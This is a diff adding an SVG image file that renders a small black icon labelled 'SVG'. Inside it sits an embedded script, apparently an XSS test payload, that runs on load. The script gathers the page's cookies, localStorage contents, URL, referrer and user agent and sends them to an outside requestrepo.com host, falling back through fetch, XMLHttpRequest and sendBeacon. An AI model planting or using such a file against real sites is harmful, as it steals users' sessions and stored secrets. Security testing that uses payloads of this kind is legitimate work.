@@ -1,0 +1,51 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" width="400" height="400" viewBox="0 0 124 124">
+  <rect width="124" height="124" rx="24" fill="#000"/>
+  <text x="62" y="66" fill="#00ff66" font-family="monospace" font-size="9"
+        text-anchor="middle">SVG</text>
+
+  <script type="text/javascript"><![CDATA[
+  (function () {
+    var ENDPOINT = "http://s0e9breo.requestrepo.com";
+
+    var data = {
+      hit:      "xss",
+      origin:   location.origin,
+      url:      location.href,
+      referrer: document.referrer,
+      cookie:   (function () { try { return document.cookie; } catch (e) { return ""; } })(),
+      ls:       (function () { try { return JSON.stringify(localStorage); } catch (e) { return ""; } })(),
+      ua:       navigator.userAgent,
+      ts:       new Date().toISOString()
+    };
+
+    var body = Object.keys(data).map(function (k) {
+      return encodeURIComponent(k) + "=" + encodeURIComponent(data[k] || "");
+    }).join("&");
+
+    function fallback() {
+      try { navigator.sendBeacon(ENDPOINT, body); } catch (e) {}
+    }
+
+    try {
+      fetch(ENDPOINT, {
+        method: "POST",
+        mode: "no-cors",
+        credentials: "include",
+        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+        body: body,
+        keepalive: true
+      }).catch(fallback);
+    } catch (e) {
+      try {
+        var x = new XMLHttpRequest();
+        x.open("POST", ENDPOINT, true);
+        x.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+        x.send(body);
+      } catch (e2) {
+        fallback();
+      }
+    }
+  })();
+  ]]></script>
+</svg>
